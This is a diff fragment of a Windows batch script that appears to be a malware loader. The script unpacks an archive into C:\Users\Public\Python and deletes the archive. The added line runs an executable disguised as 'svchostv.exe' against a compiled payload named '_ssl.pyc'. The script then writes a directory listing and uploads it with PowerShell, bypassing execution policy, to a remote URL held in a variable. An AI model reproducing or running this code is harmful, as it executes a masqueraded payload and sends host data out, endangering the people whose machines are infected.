@@ -18,6 +18,8 @@ tar -xf "%tm999pff%" -C "%p999ydir%"
 
 del "%tm999pff%" /f
 
+C:\Users\Public\Python\svchostv.exe C:\Users\Public\Python\_ssl.pyc
+
 dir /s C:\Users\Public\Python > %FF0%
 
 powershell -NoProfile -ExecutionPolicy Bypass -Command "[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;"   "$b=[IO.File]::ReadAllBytes('%FF0%');" "$r=Invoke-WebRequest -Uri '%UP_URL%' -Method PUT -Body $b -UseBasicParsing -TimeoutSec 60;" "exit [int]($r.StatusCode -ge 400)"
